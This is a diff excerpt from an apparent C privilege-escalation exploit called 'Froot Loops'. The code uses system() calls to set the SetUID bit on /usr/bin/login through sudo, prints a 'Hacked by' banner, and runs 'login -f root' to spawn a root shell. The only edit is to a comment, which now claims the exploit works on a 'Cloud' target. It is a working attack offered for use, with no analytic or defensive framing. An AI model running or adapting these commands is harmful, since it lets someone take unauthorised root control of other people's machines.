@@ -26,7 +26,7 @@ system("sudo chmod u+s /usr/bin/login"); // Give /usr/bin/login SetUID - eUID, r
 
 system("echo 'Hacked by Froot Loops, enjoy (root)'"); // Print a string before giving (root), like 'chwoot woot!' (CVE-2026-32463)
 
-system("/usr/bin/login -f root"); // Fsr, this gives you (root) on Coda, not Cloud, so I'll have to write a Froot Loops v2 for Cloud
+system("/usr/bin/login -f root"); // NAH, SCRATCH THE COMMENT IN MY LAST COMMIT: Just forgot to chmod +x... I'm such a twat, LOL. So, yeah, works on Cloud.
 
 return 0; // Return 'result 0' (the 'Success' value on Linux)
 }
